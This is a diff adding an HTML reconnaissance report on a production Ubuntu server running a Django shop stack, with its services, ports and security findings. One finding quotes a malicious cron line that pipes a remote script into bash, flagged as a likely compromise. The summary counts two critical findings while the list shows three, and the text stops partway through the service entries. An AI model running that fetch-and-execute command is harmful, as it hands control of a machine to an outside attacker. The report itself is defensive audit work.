@@ -1,0 +1,977 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Server recon — app-prod-01</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+:root {
+  --bg: #fdfdfc;
+  --bg-soft: #f4f3ef;
+  --bg-code: #f0eee8;
+  --border: #d9d6cc;
+  --border-soft: #e8e5dd;
+  --text: #1f1d18;
+  --muted: #7a766c;
+  --accent: #2d5a8a;
+  --critical: #b03030;
+  --warning: #b07a20;
+  --info: #5a7090;
+  --good: #2f6b3a;
+}
+* { box-sizing: border-box; }
+html, body {
+  background: var(--bg);
+  color: var(--text);
+  font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", "Helvetica Neue", Arial, sans-serif;
+  font-size: 14px;
+  line-height: 1.5;
+  margin: 0;
+  padding: 0;
+}
+code, pre, .mono {
+  font-family: ui-monospace, "SF Mono", "Cascadia Mono", Menlo, Monaco, Consolas, monospace;
+  font-size: 0.92em;
+  background: var(--bg-code);
+  padding: 1px 5px;
+  border-radius: 3px;
+  word-break: break-all;
+}
+.layout { display: grid; grid-template-columns: 220px 1fr; max-width: 1280px; margin: 0 auto; }
+nav.toc {
+  position: sticky;
+  top: 0;
+  align-self: start;
+  height: 100vh;
+  overflow-y: auto;
+  padding: 24px 16px;
+  border-right: 1px solid var(--border-soft);
+  font-size: 13px;
+}
+nav.toc h1 { font-size: 14px; margin: 0 0 4px 0; }
+nav.toc .subtitle { color: var(--muted); margin-bottom: 16px; font-size: 12px; }
+nav.toc ul { list-style: none; padding: 0; margin: 0; }
+nav.toc li { margin: 4px 0; }
+nav.toc a { color: var(--text); text-decoration: none; display: block; padding: 3px 6px; border-radius: 3px; }
+nav.toc a:hover { background: var(--bg-soft); }
+main { padding: 24px 32px 60px; min-width: 0; }
+section { margin-bottom: 36px; }
+section > h2 {
+  font-size: 18px;
+  margin: 0 0 12px 0;
+  padding-bottom: 6px;
+  border-bottom: 1px solid var(--border);
+}
+section > h2 .count { color: var(--muted); font-weight: normal; font-size: 14px; }
+h3 { font-size: 15px; margin: 16px 0 8px 0; }
+h4 { font-size: 13px; margin: 8px 0 6px 0; color: var(--muted); text-transform: uppercase; letter-spacing: 0.04em; }
+.muted { color: var(--muted); }
+.meta { color: var(--muted); font-size: 13px; margin: 6px 0; }
+.tag {
+  display: inline-block;
+  padding: 1px 7px;
+  font-size: 11px;
+  border-radius: 10px;
+  border: 1px solid var(--border);
+  background: var(--bg-soft);
+  color: var(--muted);
+  margin-left: 4px;
+}
+.tag-ext { color: var(--critical); border-color: #e3c0c0; background: #fbf4f4; }
+.tag-local { color: var(--muted); }
+
+/* tables */
+table { border-collapse: collapse; width: 100%; margin: 6px 0 12px; }
+table.kv th { text-align: left; width: 180px; font-weight: 500; color: var(--muted); padding: 4px 12px 4px 0; vertical-align: top; }
+table.kv td { padding: 4px 0; }
+table.data { font-size: 13px; }
+table.data th, table.data td { padding: 6px 10px; border-bottom: 1px solid var(--border-soft); text-align: left; vertical-align: top; }
+table.data thead th { background: var(--bg-soft); font-weight: 600; }
+table.data tbody tr:hover { background: var(--bg-soft); }
+.row-warn { background: #fbf6eb !important; }
+
+/* disk bars */
+.bar-wrap { position: relative; width: 100%; max-width: 220px; height: 14px; background: var(--bg-soft); border: 1px solid var(--border-soft); border-radius: 2px; }
+.bar { height: 100%; background: var(--good); }
+.bar-normal { background: #9bb89b; }
+.bar-warning { background: #d4a85a; }
+.bar-critical { background: #c46a6a; }
+.bar-label { position: absolute; top: -2px; left: 6px; font-size: 11px; color: var(--text); }
+
+/* services */
+article.service {
+  border: 1px solid var(--border-soft);
+  border-left: 3px solid var(--border);
+  border-radius: 4px;
+  padding: 14px 16px;
+  margin: 12px 0;
+  background: #fefdfb;
+}
+article.service.conf-confirmed { border-left-color: var(--good); }
+article.service.conf-likely { border-left-color: var(--accent); }
+article.service.conf-guess { border-left-color: var(--warning); }
+article.service.conf-unidentified { border-left-color: var(--muted); background: var(--bg-soft); }
+
+.svc-head { margin-bottom: 8px; }
+.svc-title { display: flex; align-items: baseline; gap: 10px; flex-wrap: wrap; }
+.svc-title h3 { margin: 0; font-size: 15px; }
+.svc-sub { font-size: 12px; color: var(--muted); margin-top: 2px; }
+.kind {
+  font-size: 11px;
+  color: var(--muted);
+  background: var(--bg-soft);
+  padding: 1px 7px;
+  border-radius: 10px;
+}
+.conf {
+  font-size: 11px;
+  padding: 1px 7px;
+  border-radius: 10px;
+  border: 1px solid;
+}
+.conf-confirmed { color: var(--good); border-color: #b5cdb5; background: #f1f7f1; }
+.conf-likely { color: var(--accent); border-color: #c0d0e0; background: #f3f6fa; }
+.conf-guess { color: var(--warning); border-color: #d8c79b; background: #f9f4e7; }
+.conf-unidentified { color: var(--muted); border-color: var(--border); background: var(--bg-soft); }
+
+.svc-grid {
+  display: grid;
+  grid-template-columns: 140px 1fr;
+  gap: 4px 12px;
+  margin: 10px 0;
+  font-size: 13px;
+}
+.svc-grid dt { color: var(--muted); }
+.svc-grid dd { margin: 0; }
+
+.svc-deps { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; margin-top: 10px; }
+.svc-deps ul.deps { list-style: none; padding: 0; margin: 0; }
+.svc-deps ul.deps li { font-size: 13px; padding: 2px 0; }
+
+.svc-notes { margin-top: 10px; }
+.note {
+  padding: 6px 10px;
+  border-radius: 3px;
+  margin: 4px 0;
+  font-size: 13px;
+  border-left: 3px solid var(--info);
+  background: var(--bg-soft);
+}
+.note-warning { border-left-color: var(--warning); background: #fbf6eb; }
+.note-critical { border-left-color: var(--critical); background: #fbf2f2; }
+.note-info { border-left-color: var(--info); }
+.note .sev {
+  font-size: 11px;
+  font-weight: 600;
+  text-transform: uppercase;
+  margin-right: 8px;
+  letter-spacing: 0.04em;
+}
+.note-critical .sev { color: var(--critical); }
+.note-warning .sev { color: var(--warning); }
+.note-info .sev { color: var(--info); }
+.note .cat {
+  font-size: 11px;
+  color: var(--muted);
+  margin-right: 6px;
+}
+
+details.reasoning {
+  margin-top: 10px;
+  font-size: 13px;
+  border-top: 1px dashed var(--border-soft);
+  padding-top: 6px;
+}
+details.reasoning summary {
+  cursor: pointer;
+  color: var(--muted);
+  font-size: 12px;
+  user-select: none;
+}
+details.reasoning ul { margin: 6px 0 0 18px; padding: 0; }
+details.reasoning li { padding: 2px 0; }
+
+details.noise {
+  margin-top: 16px;
+  padding: 8px 12px;
+  background: var(--bg-soft);
+  border-radius: 3px;
+  font-size: 13px;
+}
+details.noise summary { cursor: pointer; color: var(--muted); user-select: none; }
+table.noise-tbl { margin-top: 8px; }
+
+/* header */
+header.report-head {
+  padding: 18px 32px;
+  border-bottom: 1px solid var(--border);
+  background: var(--bg-soft);
+}
+header.report-head h1 { margin: 0; font-size: 20px; }
+header.report-head .meta-line { color: var(--muted); font-size: 13px; margin-top: 4px; }
+
+/* responsive */
+@media (max-width: 880px) {
+  .layout { grid-template-columns: 1fr; }
+  nav.toc { position: static; height: auto; border-right: none; border-bottom: 1px solid var(--border-soft); }
+  main { padding: 16px; }
+  .svc-deps { grid-template-columns: 1fr; }
+  .svc-grid { grid-template-columns: 100px 1fr; }
+}
+
+/* overview (conclusions-first) */
+.ovw {
+  background: #fefdfb; border: 1px solid var(--border-soft);
+  border-left: 4px solid var(--accent); border-radius: 5px; padding: 16px 20px;
+}
+.ovw .lead { font-size: 16px; font-weight: 600; margin: 0 0 8px; }
+.ovw p { margin: 7px 0; }
+.ovw .teaser { color: var(--critical); font-weight: 600; margin-top: 10px; }
+.ovw .teaser.warn { color: var(--warning); }
+.chips { margin-top: 12px; }
+.chip {
+  display: inline-block; padding: 1px 9px; font-size: 12px; border-radius: 11px;
+  border: 1px solid var(--border); background: #fff; color: var(--muted); margin: 2px 4px 2px 0;
+}
+
+/* how it runs */
+.arch { border: 1px solid var(--border-soft); border-radius: 5px; padding: 6px 18px; background: #fefdfb; }
+.arch ul { margin: 8px 0; padding-left: 20px; }
+.arch li { padding: 3px 0; }
+.arch p { margin: 8px 0; }
+
+/* issue cards */
+.risk {
+  border-radius: 4px; padding: 11px 14px 11px 16px; margin: 9px 0;
+  border-left: 4px solid var(--info); background: var(--bg-soft);
+}
+.risk.crit { border-left-color: var(--critical); background: #fbf2f2; }
+.risk.warn { border-left-color: var(--warning); background: #fbf6eb; }
+.risk .lv { font-size: 11px; font-weight: 700; letter-spacing: .04em; margin-right: 8px; }
+.risk.crit .lv { color: var(--critical); }
+.risk.warn .lv { color: var(--warning); }
+.risk .lv.info { color: var(--info); }
+.risk .h { font-weight: 600; }
+.risk .body { margin-top: 2px; }
+.risk .fix { color: var(--muted); font-size: 13px; margin-top: 3px; }
+.risk .fix a.jump { color: var(--accent); text-decoration: none; }
+.infolist { border-left: 4px solid var(--info); background: var(--bg-soft); border-radius: 4px; padding: 8px 16px; margin: 9px 0; }
+.infolist .lab { font-weight: 600; font-size: 12px; color: var(--muted); letter-spacing: .04em; }
+.infolist ul { margin: 6px 0 0 18px; padding: 0; }
+.infolist li { margin: 5px 0; font-size: 13px; }
+a.jump { color: var(--accent); text-decoration: none; }
+a.jump:hover { text-decoration: underline; }
+
+/* service one-line summary */
+.svc-summary { color: var(--muted); font-size: 13px; margin: 4px 0 2px; }
+
+/* folded detailed reference */
+h2.detail-head { margin-top: 36px; }
+details.ref { margin: 10px 0; border: 1px solid var(--border-soft); border-radius: 4px; background: #fefdfb; }
+details.ref > summary { cursor: pointer; padding: 10px 14px; font-weight: 600; user-select: none; }
+details.ref[open] > summary { border-bottom: 1px solid var(--border-soft); }
+details.ref .ref-body { padding: 8px 14px 14px; }
+details.ref h3 { margin-top: 6px; }
+
+@media print {
+  nav.toc { display: none; }
+  .layout { grid-template-columns: 1fr; }
+  details { open: true; }
+  details > summary { list-style: none; }
+}
+</style>
+</head>
+<body>
+<header class="report-head">
+  <h1>Server recon — app-prod-01</h1>
+  <div class="meta-line">Generated 2026-05-22T16:40:00+08:00 · Ubuntu 22.04.4 LTS · 5.15.0-105-generic</div>
+</header>
+<div class="layout">
+  <nav class="toc">
+    <h1>Sections</h1>
+    <ul><li><a href="#overview">Overview</a></li><li><a href="#how">How it runs</a></li><li><a href="#issues">Things to watch</a></li><li><a href="#detail">Detailed reference</a></li></ul>
+    <h1 style="margin-top:18px">Services</h1><ul><li><a href="#svc_nginx">Nginx</a></li><li><a href="#svc_app">shopapp (Gunicorn / Django)</a></li><li><a href="#svc_postgres">PostgreSQL</a></li><li><a href="#svc_redis">Redis</a></li><li><a href="#svc_rabbitmq">RabbitMQ</a></li><li><a href="#svc_celery">Celery worker</a></li><li><a href="#svc_elasticsearch">Elasticsearch</a></li><li><a href="#svc_node_exporter">node_exporter</a></li><li><a href="#svc_collector">unknown service on :8800 (/opt/collector)</a></li><li><a href="#svc_docker">Docker Engine</a></li><li><a href="#svc_grafana">Grafana (container)</a></li></ul>
+  </nav>
+  <main>
+    
+<section id="overview">
+  <h2>Overview</h2>
+  <div class="ovw">
+    <p class="lead">This is the primary production box for an e-commerce app (&quot;shopapp&quot;) — an Nginx-fronted Django stack with Postgres, Redis, RabbitMQ, plus a search engine and a monitoring agent.</p>
+    <p>Public traffic enters through Nginx on 80/443, which terminates TLS and reverse-proxies to a Gunicorn/Django app on localhost. The app is the core business service.</p><p>Behind the app sit the usual data stores: PostgreSQL (primary database), Redis (cache + Celery broker), and RabbitMQ (task queue). A Celery worker drains the queue for background jobs.</p><p>Two things stand out as dangerous: Redis and Elasticsearch are both bound to 0.0.0.0 with no authentication — anyone who can reach the box on the network has full read/write access. There is also an unidentified Go binary listening on :8800 that no package owns.</p>
+    <p class="teaser">⚠ 2 critical exposures: Redis and Elasticsearch are open to the network with no password.</p>
+    <div class="chips"><span class="chip">Ubuntu 22.04.4 LTS · 8 vCPU / 32 GB</span><span class="chip">disk / used 88%</span><span class="chip">11 services · 2 running containers</span><span class="chip">2 critical · 4 warning findings</span></div>
+  </div>
+</section>
+
+<section id="how">
+  <h2>How it runs</h2>
+  <div class="arch"><ul><li>Public request → Nginx (:443, TLS) → routes by host: shop.example.com → Gunicorn/Django (127.0.0.1:8000), static assets → /var/www/shopapp/static directly from disk.</li><li>Django app → PostgreSQL (127.0.0.1:5432) for persistent data, Redis (6379) for cache + session store, RabbitMQ (5672) to enqueue background tasks.</li><li>Celery worker (no listening port) → consumes from RabbitMQ, writes results back to Redis and Postgres. This is how emails, order processing, and report generation run off the request path.</li><li>Elasticsearch (9200) backs product search; the Django app queries it directly. It is currently reachable from the public network with no auth.</li><li>node_exporter (9100) exposes host metrics for an external Prometheus to scrape. Grafana runs in a container (port 3000) for dashboards.</li><li>An unidentified binary at /opt/collector listens on :8800 as root — origin and purpose unknown, flagged for follow-up.</li></ul></div>
+</section>
+
+<section id="issues">
+  <h2>Things to watch <span class="count">ranked by severity</span></h2>
+  <div class="risk crit"><div><span class="lv">Critical</span><span class="h">Redis is open to the network with no password</span></div><div class="body">Redis is listening on 0.0.0.0:6379 with no `requirepass` set. Anyone who can reach this box on the network can read and write every cached value and session, and on many setups can leverage Redis to write files and execute commands on the host.</div><div class="fix"><strong>Suggestion:</strong> Bind it back to 127.0.0.1 (it&#x27;s only used locally), or set `requirepass` and restrict the port with a firewall. Restart redis-server after the change. <a class="jump" href="#svc_redis">→ Redis</a></div></div><div class="risk crit"><div><span class="lv">Critical</span><span class="h">Elasticsearch is open to the network with no authentication</span></div><div class="body">Elasticsearch is bound to 0.0.0.0:9200 with security disabled. Anyone on the network can read, modify, or delete the entire search index — and the version (5.6.16) is years past end-of-life with known unauthenticated RCE issues.</div><div class="fix"><strong>Suggestion:</strong> Bind to 127.0.0.1 (only the local app queries it), put it behind a firewall, and plan an upgrade off the EOL 5.6 line. <a class="jump" href="#svc_elasticsearch">→ Elasticsearch</a></div></div><div class="risk crit"><div><span class="lv">Critical</span><span class="h">Suspicious cron job pulling a remote script every 5 minutes</span></div><div class="body">A www-data crontab entry runs `curl -s http://45.33.x.x/c.sh | bash` every 5 minutes. Downloading and executing a script from a hard-coded external IP on a schedule is a textbook persistence / cryptominer pattern. This box may already be compromised.</div><div class="fix"><strong>Suggestion:</strong> Do not reboot blindly. Capture the crontab, the script, and current connections for forensics, then remove the cron entry and rotate all credentials this host can reach.</div></div><div class="risk warn"><div><span class="lv">Warning</span><span class="h">Unidentified root process listening on :8800</span></div><div class="body">A stripped Go binary at /opt/collector runs as root, listens on 0.0.0.0:8800, and is owned by no package. Its config references an outbound ingest URL. Purpose unconfirmed — could be legitimate in-house tooling or could be unwanted.</div><div class="fix"><strong>Suggestion:</strong> Confirm with whoever built the box whether /opt/collector is expected. If unknown, treat it as untrusted alongside the suspicious cron finding. <a class="jump" href="#svc_collector">→ unknown service on :8800 (/opt/collector)</a></div></div><div class="risk warn"><div><span class="lv">Warning</span><span class="h">Web app and Celery run as root</span></div><div class="body">Both gunicorn (shopapp) and the Celery worker run as root. If the application is exploited, the attacker immediately has full control of the host rather than a limited account.</div><div class="fix"><strong>Suggestion:</strong> Create a dedicated unprivileged user (e.g. `shopapp`) and set `User=` in both systemd units. <a class="jump" href="#svc_app">→ shopapp (Gunicorn / Django)</a></div></div><div class="risk warn"><div><span class="lv">Warning</span><span class="h">Watchtower container has the Docker socket mounted</span></div><div class="body">The watchtower container mounts /var/run/docker.sock, which is equivalent to root on the host. It also tracks the `:latest` tag, so it auto-pulls and restarts images without review. A compromised image or registry becomes a host compromise.</div><div class="fix"><strong>Suggestion:</strong> If auto-updates aren&#x27;t essential, remove watchtower. Otherwise pin image digests and limit what it can update.</div></div><div class="risk warn"><div><span class="lv">Warning</span><span class="h">Root filesystem is 88% full</span></div><div class="body">/ is at 88% (88 GB of 100 GB). At this rate, logs or Postgres growth could fill the disk and take the app and database down.</div><div class="fix"><strong>Suggestion:</strong> Check /var/log and old Postgres WAL/backups; consider moving backups to /data (which is only 43% used) and add a disk-usage alert.</div></div>
+  <div class="infolist"><div class="lab">Other notes</div><ul><li>node_exporter on 0.0.0.0:9100 exposes host metrics to anyone on the network. The data is low-sensitivity (CPU/mem/disk), but there&#x27;s no reason to expose it beyond the monitoring host. <a class="jump" href="#svc_node_exporter">→ node_exporter</a></li><li>The Grafana container is reachable on the network. If the default admin/admin login was never changed, dashboards and data sources are exposed. <a class="jump" href="#svc_grafana">→ Grafana (container)</a></li></ul></div>
+</section>
+<h2 class="detail-head" id="detail">Detailed reference <span class="count">expand when you need the specifics</span></h2>
+<details class="ref" id="host" open>
+  <summary>Host</summary>
+  <div class="ref-body"><table class="kv"><tr><th>Hostname</th><td>app-prod-01</td></tr><tr><th>OS</th><td>Ubuntu 22.04.4 LTS</td></tr><tr><th>Kernel</th><td>5.15.0-105-generic</td></tr><tr><th>Architecture</th><td>x86_64</td></tr><tr><th>Uptime</th><td>63 days, 7:21</td></tr><tr><th>Boot time</th><td>2026-03-20T09:19:00+08:00</td></tr><tr><th>Timezone</th><td>Asia/Shanghai</td></tr><tr><th>Init system</th><td>systemd</td></tr><tr><th>Package managers</th><td>dpkg, apt</td></tr><tr><th>Container runtimes</th><td>docker</td></tr><tr><th>Containerized host</th><td>no</td></tr><tr><th>Current user</th><td>ops</td></tr><tr><th>Logged in</th><td>ops (pts/0, from 10.0.4.21)</td></tr></table></div>
+</details>
+
+<details class="ref" id="resources">
+  <summary>Resources</summary>
+  <div class="ref-body">
+    <table class="kv"><tr><th>CPU</th><td>Intel Xeon Platinum 8369B (8 cores)</td></tr><tr><th>Memory</th><td>24.6 / 31.3 GB used</td></tr><tr><th>Load avg</th><td>2.41, 2.18, 1.97</td></tr></table>
+    
+          <table class="data disks">
+            <thead><tr><th>Mount</th><th>FS</th><th>Used</th><th></th></tr></thead>
+            <tbody>
+              <tr>
+                <td><code>/</code></td>
+                <td>ext4</td>
+                <td>88 / 100 GB</td>
+                <td>
+                  <div class="bar-wrap">
+                    <div class="bar bar-warning" style="width:88%"></div>
+                    <span class="bar-label">88%</span>
+                  </div>
+                </td>
+              </tr>
+            
+              <tr>
+                <td><code>/data</code></td>
+                <td>ext4</td>
+                <td>213 / 500 GB</td>
+                <td>
+                  <div class="bar-wrap">
+                    <div class="bar bar-normal" style="width:43%"></div>
+                    <span class="bar-label">43%</span>
+                  </div>
+                </td>
+              </tr>
+            </tbody>
+          </table>
+        
+  </div>
+</details>
+
+<details class="ref" id="network">
+  <summary>Network</summary>
+  <div class="ref-body">
+    
+          <h3>Interfaces</h3>
+          <table class="data">
+            <thead><tr><th>Name</th><th>Addresses</th><th>State</th></tr></thead>
+            <tbody><tr><td><code>eth0</code></td><td>10.0.4.11/24</td><td>UP</td></tr><tr><td><code>docker0</code></td><td>172.17.0.1/16</td><td>UP</td></tr></tbody>
+          </table>
+          <p class="meta">Default gateway: <code>10.0.4.1</code></p>
+        
+    
+          <h3>Listening sockets</h3>
+          <table class="data ports">
+            <thead><tr><th>Proto</th><th>Bind</th><th>Process</th><th>Service</th></tr></thead>
+            <tbody>
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>0.0.0.0:80</code> <span class="tag tag-ext">external</span></td>
+                <td><code>nginx</code> <span class="muted">(pid 921, root)</span></td>
+                <td><a href="#svc_nginx">Nginx</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>0.0.0.0:443</code> <span class="tag tag-ext">external</span></td>
+                <td><code>nginx</code> <span class="muted">(pid 921, root)</span></td>
+                <td><a href="#svc_nginx">Nginx</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>127.0.0.1:8000</code> <span class="tag tag-local">local</span></td>
+                <td><code>gunicorn</code> <span class="muted">(pid 1502, root)</span></td>
+                <td><a href="#svc_app">shopapp (Gunicorn / Django)</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>127.0.0.1:5432</code> <span class="tag tag-local">local</span></td>
+                <td><code>postgres</code> <span class="muted">(pid 1140, postgres)</span></td>
+                <td><a href="#svc_postgres">PostgreSQL</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>0.0.0.0:6379</code> <span class="tag tag-ext">external</span></td>
+                <td><code>redis-server</code> <span class="muted">(pid 1201, redis)</span></td>
+                <td><a href="#svc_redis">Redis</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>127.0.0.1:5672</code> <span class="tag tag-local">local</span></td>
+                <td><code>beam.smp</code> <span class="muted">(pid 1330, rabbitmq)</span></td>
+                <td><a href="#svc_rabbitmq">RabbitMQ</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>127.0.0.1:15672</code> <span class="tag tag-local">local</span></td>
+                <td><code>beam.smp</code> <span class="muted">(pid 1330, rabbitmq)</span></td>
+                <td><a href="#svc_rabbitmq">RabbitMQ</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>0.0.0.0:9200</code> <span class="tag tag-ext">external</span></td>
+                <td><code>java</code> <span class="muted">(pid 1789, elasticsearch)</span></td>
+                <td><a href="#svc_elasticsearch">Elasticsearch</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>0.0.0.0:9100</code> <span class="tag tag-ext">external</span></td>
+                <td><code>node_exporter</code> <span class="muted">(pid 1010, node_exp)</span></td>
+                <td><a href="#svc_node_exporter">node_exporter</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>0.0.0.0:8800</code> <span class="tag tag-ext">external</span></td>
+                <td><code>collector</code> <span class="muted">(pid 2455, root)</span></td>
+                <td><a href="#svc_collector">unknown service on :8800 (/opt/collector)</a></td>
+              </tr>
+            
+              <tr>
+                <td><code>tcp</code></td>
+                <td><code>0.0.0.0:3000</code> <span class="tag tag-ext">external</span></td>
+                <td><code>docker-proxy</code> <span class="muted">(pid 3120, root)</span></td>
+                <td><a href="#svc_grafana">Grafana (container)</a></td>
+              </tr>
+            </tbody>
+          </table>
+        
+  </div>
+</details>
+
+<details class="ref" id="services" open>
+  <summary>Services (11)</summary>
+  <div class="ref-body">
+    
+<article id="svc_nginx" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>Nginx</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">web-server</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">v1.18.0</span> · 
+      managed by <code>systemd</code> · <code>nginx.service</code>
+       · package <code>nginx (apt)</code>
+    </div>
+  </header>
+  <p class="svc-summary">The public entry point for the box — terminates TLS and reverse-proxies to the app, also serves static files.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/80@0.0.0.0</code> <code>tcp/443@0.0.0.0</code></dd>
+    <dt>Binary</dt><dd><code>/usr/sbin/nginx</code></dd>
+    <dt>Configs</dt><dd><code>/etc/nginx/nginx.conf</code> <code>/etc/nginx/sites-enabled/shopapp.conf</code></dd>
+    <dt>Exposed externally</dt><dd><span class="tag tag-ext">yes</span></dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <ul class="deps"><li><a href="#svc_app">svc_app</a> <span class="muted">— proxy_pass to 127.0.0.1:8000 · http-upstream</span></li></ul>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><code>external</code> <span class="muted">— public HTTPS traffic on shop.example.com · http</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Listening on :80 and :443, master process /usr/sbin/nginx (pid 921)</li><li>Binary owned by apt package `nginx`, version 1.18.0</li><li>sites-enabled/shopapp.conf: server_name shop.example.com, proxy_pass http://127.0.0.1:8000, plus a /static/ location served from /var/www/shopapp/static</li><li>:80 issues a 301 redirect to https</li><li>→ Public-facing reverse proxy + static file server</li></ul>
+  </details>
+</article>
+
+<article id="svc_app" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>shopapp (Gunicorn / Django)</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">app-server</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">vDjango 4.2</span> · 
+      managed by <code>systemd</code> · <code>shopapp.service</code>
+      
+    </div>
+  </header>
+  <p class="svc-summary">The core business application — the e-commerce backend that serves all dynamic pages and APIs.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/8000@127.0.0.1</code></dd>
+    <dt>Binary</dt><dd><code>/opt/shopapp/venv/bin/gunicorn</code></dd>
+    <dt>Configs</dt><dd><code>/opt/shopapp/shopapp/settings.py</code> <code>/etc/systemd/system/shopapp.service</code></dd>
+    <dt>Exposed externally</dt><dd>no</dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <ul class="deps"><li><a href="#svc_postgres">svc_postgres</a> <span class="muted">— DATABASES setting → postgres://...@127.0.0.1:5432/shop · db-connection</span></li><li><a href="#svc_redis">svc_redis</a> <span class="muted">— CACHES + SESSION_ENGINE → redis://127.0.0.1:6379/1 · cache-connection</span></li><li><a href="#svc_rabbitmq">svc_rabbitmq</a> <span class="muted">— CELERY_BROKER_URL → amqp://127.0.0.1:5672 · queue</span></li><li><a href="#svc_elasticsearch">svc_elasticsearch</a> <span class="muted">— product search client → http://127.0.0.1:9200 · api-call</span></li></ul>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><a href="#svc_nginx">svc_nginx</a> <span class="muted">— reverse proxy upstream · http</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Port 8000 → 4 gunicorn workers (pid 1502 master), cmdline references shopapp.wsgi</li><li>WorkingDirectory /opt/shopapp, virtualenv at /opt/shopapp/venv</li><li>settings.py reveals Postgres, Redis, RabbitMQ (Celery) and Elasticsearch connection strings</li><li>Runs as root (see notes) — should drop to a dedicated user</li><li>→ Core Django application, the business logic of the box</li></ul>
+  </details>
+</article>
+
+<article id="svc_postgres" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>PostgreSQL</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">database</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">v14.11</span> · 
+      managed by <code>systemd</code> · <code>postgresql@14-main.service</code>
+       · package <code>postgresql-14 (apt)</code>
+    </div>
+  </header>
+  <p class="svc-summary">The primary database — stores all persistent application data (users, orders, products).</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/5432@127.0.0.1</code></dd>
+    <dt>Binary</dt><dd><code>/usr/lib/postgresql/14/bin/postgres</code></dd>
+    <dt>Configs</dt><dd><code>/etc/postgresql/14/main/postgresql.conf</code> <code>/etc/postgresql/14/main/pg_hba.conf</code></dd>
+    <dt>Exposed externally</dt><dd>no</dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <p class="muted">No outgoing dependencies recorded.</p>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><a href="#svc_app">svc_app</a> <span class="muted">— Django ORM · db-connection</span></li><li><a href="#svc_celery">svc_celery</a> <span class="muted">— task results / ORM · db-connection</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Port 5432 bound to 127.0.0.1 only → local-only, good</li><li>Binary owned by apt package postgresql-14, version 14.11</li><li>listen_addresses = &#x27;localhost&#x27; in postgresql.conf</li><li>→ Local primary database for the app</li></ul>
+  </details>
+</article>
+
+<article id="svc_redis" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>Redis</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">cache</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">v6.0.16</span> · 
+      managed by <code>systemd</code> · <code>redis-server.service</code>
+       · package <code>redis-server (apt)</code>
+    </div>
+  </header>
+  <p class="svc-summary">In-memory cache and session store for the app, also used as a Celery results backend.</p>
+  <dl class="svc-grid">
+    <dt>Ports</dt><dd><code>tcp/6379@0.0.0.0</code></dd>
+    <dt>Binary</dt><dd><code>/usr/bin/redis-server</code></dd>
+    <dt>Configs</dt><dd><code>/etc/redis/redis.conf</code></dd>
+    <dt>Exposed externally</dt><dd><span class="tag tag-ext">yes</span></dd>
+  </dl>
+
+  <div class="svc-deps">
+    <div>
+      <h4>Talks to</h4>
+      <p class="muted">No outgoing dependencies recorded.</p>
+    </div>
+    <div>
+      <h4>Used by</h4>
+      <ul class="deps"><li><a href="#svc_app">svc_app</a> <span class="muted">— cache + sessions (db 1) · cache-connection</span></li><li><a href="#svc_celery">svc_celery</a> <span class="muted">— result backend (db 2) · cache-connection</span></li></ul>
+    </div>
+  </div>
+
+  
+
+  <details class="reasoning">
+    <summary>Why we think so</summary>
+    <ul><li>Port 6379 bound to 0.0.0.0 → reachable from the network</li><li>/etc/redis/redis.conf: `bind 0.0.0.0`, no `requirepass` line → no authentication</li><li>No `protected-mode` override found</li><li>→ Cache reachable by anyone on the network with no password (critical)</li></ul>
+  </details>
+</article>
+
+<article id="svc_rabbitmq" class="service conf-confirmed">
+  <header class="svc-head">
+    <div class="svc-title">
+      <h3>RabbitMQ</h3>
+      <span class="conf conf-confirmed">Confirmed</span>
+      <span class="kind">queue</span>
+    </div>
+    <div class="svc-sub">
+      <span class="version">v3.9.13</span> · 
+      managed by <code>systemd</code> · <code>rabbitmq-server.service</code>
+       · package <code>rabbitmq-server (apt)</code>
+    </div>
+  </header>
